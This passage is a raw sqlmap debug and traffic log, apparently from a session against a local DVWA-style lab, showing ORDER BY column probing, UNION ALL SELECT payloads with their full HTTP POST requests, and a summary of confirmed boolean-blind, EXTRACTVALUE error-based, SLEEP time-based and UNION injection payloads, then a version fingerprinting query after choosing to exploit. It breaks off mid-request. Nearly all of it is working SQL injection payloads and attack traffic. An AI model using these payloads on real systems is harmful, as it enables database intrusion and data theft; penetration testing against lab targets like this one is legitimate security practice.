+[09:46:14] [DEBUG] skipping test 'PostgreSQL error-based - ORDER BY, GROUP BY clause (GENERATE_SERIES)' because the payload for error-based has already been identified
+[09:46:14] [DEBUG] skipping test 'Microsoft SQL Server/Sybase error-based - ORDER BY clause' because the payload for error-based has already been identified
+[09:46:14] [DEBUG] skipping test 'Oracle error-based - ORDER BY, GROUP BY clause' because the payload for error-based has already been identified
+[09:46:14] [DEBUG] skipping test 'Firebird error-based - ORDER BY clause' because the payload for error-based has already been identified
+[09:46:14] [DEBUG] skipping test 'IBM DB2 error-based - ORDER BY clause' because the payload for error-based has already been identified
+[09:46:14] [DEBUG] skipping test 'Microsoft SQL Server error-based - Stacking (RAISERROR)' because the payload for error-based has already been identified
+[09:46:14] [DEBUG] skipping test 'Microsoft SQL Server/Sybase error-based - Stacking (EXEC)' because the payload for error-based has already been identified
+[09:46:14] [DEBUG] skipping test 'PostgreSQL inline queries' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'Microsoft SQL Server/Sybase inline queries' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'Oracle inline queries' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'SQLite inline queries' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'Firebird inline queries' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'ClickHouse inline queries' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'PostgreSQL > 8.1 stacked queries (comment)' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'PostgreSQL > 8.1 stacked queries' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'PostgreSQL stacked queries (heavy query - comment)' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'PostgreSQL stacked queries (heavy query)' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'PostgreSQL < 8.2 stacked queries (Glibc - comment)' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'PostgreSQL < 8.2 stacked queries (Glibc)' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'Microsoft SQL Server/Sybase stacked queries (comment)' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'Microsoft SQL Server/Sybase stacked queries (DECLARE - comment)' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'Microsoft SQL Server/Sybase stacked queries' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'Microsoft SQL Server/Sybase stacked queries (DECLARE)' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'Oracle stacked queries (DBMS_PIPE.RECEIVE_MESSAGE - comment)' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'Oracle stacked queries (DBMS_PIPE.RECEIVE_MESSAGE)' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'Oracle stacked queries (heavy query - comment)' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'Oracle stacked queries (heavy query)' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'Oracle stacked queries (DBMS_LOCK.SLEEP - comment)' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'Oracle stacked queries (DBMS_LOCK.SLEEP)' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'Oracle stacked queries (USER_LOCK.SLEEP - comment)' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'Oracle stacked queries (USER_LOCK.SLEEP)' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'IBM DB2 stacked queries (heavy query - comment)' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'IBM DB2 stacked queries (heavy query)' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'SQLite > 2.0 stacked queries (heavy query - comment)' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'SQLite > 2.0 stacked queries (heavy query)' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'Firebird stacked queries (heavy query - comment)' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'Firebird stacked queries (heavy query)' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'SAP MaxDB stacked queries (heavy query - comment)' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'SAP MaxDB stacked queries (heavy query)' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'HSQLDB >= 1.7.2 stacked queries (heavy query - comment)' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'HSQLDB >= 1.7.2 stacked queries (heavy query)' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'HSQLDB >= 2.0 stacked queries (heavy query - comment)' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'HSQLDB >= 2.0 stacked queries (heavy query)' because its declared DBMS is different than identified
+[09:46:14] [DEBUG] skipping test 'PostgreSQL > 8.1 AND time-based blind' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'PostgreSQL > 8.1 OR time-based blind' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'PostgreSQL > 8.1 AND time-based blind (comment)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'PostgreSQL > 8.1 OR time-based blind (comment)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'PostgreSQL AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'PostgreSQL OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'PostgreSQL AND time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'PostgreSQL OR time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Microsoft SQL Server/Sybase time-based blind (IF)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Microsoft SQL Server/Sybase time-based blind (IF - comment)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Microsoft SQL Server/Sybase AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Microsoft SQL Server/Sybase OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Microsoft SQL Server/Sybase AND time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Microsoft SQL Server/Sybase OR time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Oracle AND time-based blind' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Oracle OR time-based blind' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Oracle AND time-based blind (comment)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Oracle OR time-based blind (comment)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Oracle AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Oracle OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Oracle AND time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Oracle OR time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'IBM DB2 AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'IBM DB2 OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'IBM DB2 AND time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'IBM DB2 OR time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'SQLite > 2.0 AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'SQLite > 2.0 OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'SQLite > 2.0 AND time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'SQLite > 2.0 OR time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'CUBRID AND time-based blind (SLEEP)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'CUBRID OR time-based blind (SLEEP)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Firebird >= 2.0 AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Firebird >= 2.0 OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Firebird >= 2.0 AND time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Firebird >= 2.0 OR time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'SAP MaxDB AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'SAP MaxDB OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'SAP MaxDB AND time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'SAP MaxDB OR time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'HSQLDB >= 1.7.2 AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'HSQLDB >= 1.7.2 OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'HSQLDB >= 1.7.2 AND time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'HSQLDB >= 1.7.2 OR time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'HSQLDB > 2.0 AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'HSQLDB > 2.0 OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'HSQLDB > 2.0 AND time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'HSQLDB > 2.0 OR time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Informix AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Informix OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Informix AND time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Informix OR time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'ClickHouse AND time-based blind (sleepEachRow)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'ClickHouse OR time-based blind (sleepEachRow)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'ClickHouse AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'ClickHouse OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'PostgreSQL > 8.1 time-based blind - Parameter replace' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'PostgreSQL time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Microsoft SQL Server/Sybase time-based blind - Parameter replace (heavy queries)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Oracle time-based blind - Parameter replace (DBMS_SESSION.SLEEP)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Oracle time-based blind - Parameter replace (DBMS_LOCK.SLEEP)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Oracle time-based blind - Parameter replace (DBMS_PIPE.RECEIVE_MESSAGE)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Oracle time-based blind - Parameter replace (heavy queries)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'SQLite > 2.0 time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Firebird time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'SAP MaxDB time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'IBM DB2 time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'HSQLDB >= 1.7.2 time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'HSQLDB > 2.0 time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Informix time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'PostgreSQL > 8.1 time-based blind - ORDER BY, GROUP BY clause' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'PostgreSQL time-based blind - ORDER BY, GROUP BY clause (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Microsoft SQL Server/Sybase time-based blind - ORDER BY clause (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Oracle time-based blind - ORDER BY, GROUP BY clause (DBMS_SESSION.SLEEP)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Oracle time-based blind - ORDER BY, GROUP BY clause (DBMS_LOCK.SLEEP)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Oracle time-based blind - ORDER BY, GROUP BY clause (DBMS_PIPE.RECEIVE_MESSAGE)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'Oracle time-based blind - ORDER BY, GROUP BY clause (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'HSQLDB >= 1.7.2 time-based blind - ORDER BY, GROUP BY clause (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'HSQLDB > 2.0 time-based blind - ORDER BY, GROUP BY clause (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'SAP HANA AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'SAP HANA OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'SAP HANA AND time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[09:46:14] [DEBUG] skipping test 'SAP HANA time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[09:46:14] [INFO] testing 'Generic UNION query (NULL) - 1 to 20 columns'
+[09:46:14] [INFO] automatically extending ranges for UNION query injection technique tests as there is at least one other (potential) technique found
+[09:46:14] [PAYLOAD] 1 ORDER BY 1-- -
+[09:46:14] [TRAFFIC OUT] HTTP request [#78]:
+POST /vulnerabilities/sqli/ HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=medium
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Content-Type: application/x-www-form-urlencoded; charset=utf-8
+Connection: keep-alive
+Content-length: 41
+
+id=1%20ORDER%20BY%201--%20-&Submit=Submit
+
+[09:46:14] [PAYLOAD] 1 ORDER BY 5837-- -
+[09:46:14] [TRAFFIC OUT] HTTP request [#79]:
+POST /vulnerabilities/sqli/ HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=medium
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Content-Type: application/x-www-form-urlencoded; charset=utf-8
+Connection: keep-alive
+Content-length: 44
+
+id=1%20ORDER%20BY%205837--%20-&Submit=Submit
+
+[09:46:14] [INFO] 'ORDER BY' technique appears to be usable. This should reduce the time needed to find the right number of query columns. Automatically extending the range for current UNION query injection technique test
+[09:46:14] [PAYLOAD] 1 ORDER BY 10-- -
+[09:46:14] [TRAFFIC OUT] HTTP request [#80]:
+POST /vulnerabilities/sqli/ HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=medium
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Content-Type: application/x-www-form-urlencoded; charset=utf-8
+Connection: keep-alive
+Content-length: 42
+
+id=1%20ORDER%20BY%2010--%20-&Submit=Submit
+
+[09:46:14] [PAYLOAD] 1 ORDER BY 6-- -
+[09:46:14] [TRAFFIC OUT] HTTP request [#81]:
+POST /vulnerabilities/sqli/ HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=medium
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Content-Type: application/x-www-form-urlencoded; charset=utf-8
+Connection: keep-alive
+Content-length: 41
+
+id=1%20ORDER%20BY%206--%20-&Submit=Submit
+
+[09:46:14] [PAYLOAD] 1 ORDER BY 4-- -
+[09:46:14] [TRAFFIC OUT] HTTP request [#82]:
+POST /vulnerabilities/sqli/ HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=medium
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Content-Type: application/x-www-form-urlencoded; charset=utf-8
+Connection: keep-alive
+Content-length: 41
+
+id=1%20ORDER%20BY%204--%20-&Submit=Submit
+
+[09:46:14] [PAYLOAD] 1 ORDER BY 3-- -
+[09:46:14] [TRAFFIC OUT] HTTP request [#83]:
+POST /vulnerabilities/sqli/ HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=medium
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Content-Type: application/x-www-form-urlencoded; charset=utf-8
+Connection: keep-alive
+Content-length: 41
+
+id=1%20ORDER%20BY%203--%20-&Submit=Submit
+
+[09:46:14] [PAYLOAD] 1 ORDER BY 2-- -
+[09:46:14] [TRAFFIC OUT] HTTP request [#84]:
+POST /vulnerabilities/sqli/ HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=medium
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Content-Type: application/x-www-form-urlencoded; charset=utf-8
+Connection: keep-alive
+Content-length: 41
+
+id=1%20ORDER%20BY%202--%20-&Submit=Submit
+
+[09:46:14] [INFO] target URL appears to have 2 columns in query
+[09:46:14] [PAYLOAD] 1 UNION ALL SELECT CONCAT(0x716a706a71,0x6d754562575441684d676a76494c43436d4f52775a5371577a7875525a6955736e4c7a71696a4b43,0x716b767171),NULL-- -
+[09:46:14] [TRAFFIC OUT] HTTP request [#85]:
+POST /vulnerabilities/sqli/ HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=medium
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Content-Type: application/x-www-form-urlencoded; charset=utf-8
+Connection: keep-alive
+Content-length: 181
+
+id=1%20UNION%20ALL%20SELECT%20CONCAT%280x716a706a71%2C0x6d754562575441684d676a76494c43436d4f52775a5371577a7875525a6955736e4c7a71696a4b43%2C0x716b767171%29%2CNULL--%20-&Submit=Submit
+
+[09:46:14] [PAYLOAD] 1 UNION ALL SELECT CONCAT(0x716a706a71,0x6d754562575441684d676a76494c43436d4f52775a5371577a7875525a6955736e4c7a71696a4b43,0x716b767171),NULL UNION ALL SELECT CONCAT(0x716a706a71,0x507a73676773445a486274545441794551756357587745456a7a7845627464566a70584f6d4e5446,0x716b767171),NULL-- -
+[09:46:14] [TRAFFIC OUT] HTTP request [#86]:
+POST /vulnerabilities/sqli/ HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=medium
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Content-Type: application/x-www-form-urlencoded; charset=utf-8
+Connection: keep-alive
+Content-length: 338
+
+id=1%20UNION%20ALL%20SELECT%20CONCAT%280x716a706a71%2C0x6d754562575441684d676a76494c43436d4f52775a5371577a7875525a6955736e4c7a71696a4b43%2C0x716b767171%29%2CNULL%20UNION%20ALL%20SELECT%20CONCAT%280x716a706a71%2C0x507a73676773445a486274545441794551756357587745456a7a7845627464566a70584f6d4e5446%2C0x716b767171%29%2CNULL--%20-&Submit=Submit
+
+[09:46:14] [PAYLOAD] 1 UNION ALL SELECT CONCAT(0x716a706a71,0x6d754562575441684d676a76494c43436d4f52775a5371577a7875525a6955736e4c7a71696a4b43,0x716b767171),NULL FROM (SELECT 0 AS AdLV UNION SELECT 1 UNION SELECT 2 UNION SELECT 3 UNION SELECT 4 UNION SELECT 5 UNION SELECT 6 UNION SELECT 7 UNION SELECT 8 UNION SELECT 9 UNION SELECT 10 UNION SELECT 11 UNION SELECT 12 UNION SELECT 13 UNION SELECT 14) AS eMRc-- -
+[09:46:14] [TRAFFIC OUT] HTTP request [#87]:
+POST /vulnerabilities/sqli/ HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=medium
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Content-Type: application/x-www-form-urlencoded; charset=utf-8
+Connection: keep-alive
+Content-length: 530
+
+id=1%20UNION%20ALL%20SELECT%20CONCAT%280x716a706a71%2C0x6d754562575441684d676a76494c43436d4f52775a5371577a7875525a6955736e4c7a71696a4b43%2C0x716b767171%29%2CNULL%20FROM%20%28SELECT%200%20AS%20AdLV%20UNION%20SELECT%201%20UNION%20SELECT%202%20UNION%20SELECT%203%20UNION%20SELECT%204%20UNION%20SELECT%205%20UNION%20SELECT%206%20UNION%20SELECT%207%20UNION%20SELECT%208%20UNION%20SELECT%209%20UNION%20SELECT%2010%20UNION%20SELECT%2011%20UNION%20SELECT%2012%20UNION%20SELECT%2013%20UNION%20SELECT%2014%29%20AS%20eMRc--%20-&Submit=Submit
+
+[09:46:14] [INFO] POST parameter 'id' is 'Generic UNION query (NULL) - 1 to 20 columns' injectable
+[09:46:14] [DEBUG] skipping test 'Generic UNION query (random number) - 1 to 20 columns' because the payload for UNION query has already been identified
+[09:46:14] [DEBUG] skipping test 'Generic UNION query (NULL) - 21 to 40 columns' because the payload for UNION query has already been identified
+[09:46:14] [DEBUG] skipping test 'Generic UNION query (random number) - 21 to 40 columns' because the payload for UNION query has already been identified
+[09:46:14] [DEBUG] skipping test 'Generic UNION query (NULL) - 41 to 60 columns' because the payload for UNION query has already been identified
+[09:46:14] [DEBUG] skipping test 'Generic UNION query (random number) - 41 to 60 columns' because the payload for UNION query has already been identified
+[09:46:14] [DEBUG] skipping test 'Generic UNION query (NULL) - 61 to 80 columns' because the payload for UNION query has already been identified
+[09:46:14] [DEBUG] skipping test 'Generic UNION query (random number) - 61 to 80 columns' because the payload for UNION query has already been identified
+[09:46:14] [DEBUG] skipping test 'Generic UNION query (NULL) - 81 to 100 columns' because the payload for UNION query has already been identified
+[09:46:14] [DEBUG] skipping test 'Generic UNION query (random number) - 81 to 100 columns' because the payload for UNION query has already been identified
+[09:46:14] [DEBUG] skipping test 'MySQL UNION query (NULL) - 1 to 20 columns' because the payload for UNION query has already been identified
+[09:46:14] [DEBUG] skipping test 'MySQL UNION query (random number) - 1 to 20 columns' because the payload for UNION query has already been identified
+[09:46:14] [DEBUG] skipping test 'MySQL UNION query (NULL) - 21 to 40 columns' because the payload for UNION query has already been identified
+[09:46:14] [DEBUG] skipping test 'MySQL UNION query (random number) - 21 to 40 columns' because the payload for UNION query has already been identified
+[09:46:14] [DEBUG] skipping test 'MySQL UNION query (NULL) - 41 to 60 columns' because the payload for UNION query has already been identified
+[09:46:14] [DEBUG] skipping test 'MySQL UNION query (random number) - 41 to 60 columns' because the payload for UNION query has already been identified
+[09:46:14] [DEBUG] skipping test 'MySQL UNION query (NULL) - 61 to 80 columns' because the payload for UNION query has already been identified
+[09:46:14] [DEBUG] skipping test 'MySQL UNION query (random number) - 61 to 80 columns' because the payload for UNION query has already been identified
+[09:46:14] [DEBUG] skipping test 'MySQL UNION query (NULL) - 81 to 100 columns' because the payload for UNION query has already been identified
+[09:46:14] [DEBUG] skipping test 'MySQL UNION query (random number) - 81 to 100 columns' because the payload for UNION query has already been identified
+[09:46:14] [DEBUG] checking for filtered characters
+POST parameter 'id' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+[09:46:14] [DEBUG] used the default behavior, running in batch mode
+sqlmap identified the following injection point(s) with a total of 82 HTTP(s) requests:
+---
+Parameter: id (POST)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause (subquery - comment)
+    Payload: id=1 AND 2409=(SELECT (CASE WHEN (2409=2409) THEN 2409 ELSE (SELECT 6760 UNION SELECT 2602) END))-- -&Submit=Submit
+    Vector: AND [RANDNUM]=(SELECT (CASE WHEN ([INFERENCE]) THEN [RANDNUM] ELSE (SELECT [RANDNUM1] UNION SELECT [RANDNUM2]) END))[GENERIC_SQL_COMMENT]
+
+    Type: error-based
+    Title: MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)
+    Payload: id=1 AND EXTRACTVALUE(6412,CONCAT(0x5c,0x716a706a71,(SELECT (ELT(6412=6412,1))),0x716b767171))&Submit=Submit
+    Vector: AND EXTRACTVALUE([RANDNUM],CONCAT('\','[DELIMITER_START]',([QUERY]),'[DELIMITER_STOP]'))
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: id=1 AND (SELECT 8637 FROM (SELECT(!SLEEP(5)))LWAp)&Submit=Submit
+    Vector: AND (SELECT [RANDNUM] FROM (SELECT(!SLEEP([SLEEPTIME]-(IF([INFERENCE],0,[SLEEPTIME])))))[RANDSTR])
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 2 columns
+    Payload: id=1 UNION ALL SELECT CONCAT(0x716a706a71,0x6d754562575441684d676a76494c43436d4f52775a5371577a7875525a6955736e4c7a71696a4b43,0x716b767171),NULL-- -&Submit=Submit
+    Vector:  UNION ALL SELECT [QUERY],NULL-- -
+---
+do you want to exploit this SQL injection? [Y/n] Y
+[09:46:14] [DEBUG] used the default behavior, running in batch mode
+[09:46:14] [INFO] the back-end DBMS is MySQL
+[09:46:14] [PAYLOAD] 1 UNION ALL SELECT CONCAT(0x716a706a71,(CASE WHEN (VERSION() LIKE 0x254d61726961444225) THEN 1 ELSE 0 END),0x716b767171),NULL-- -
+[09:46:14] [TRAFFIC OUT] HTTP request [#88]:
+POST /vulnerabilities/sqli/ HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=medium
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Content-Type: application/x-www-form-urlencoded; charset=utf-8
+Connection: keep-alive
+Content-length: 196
+
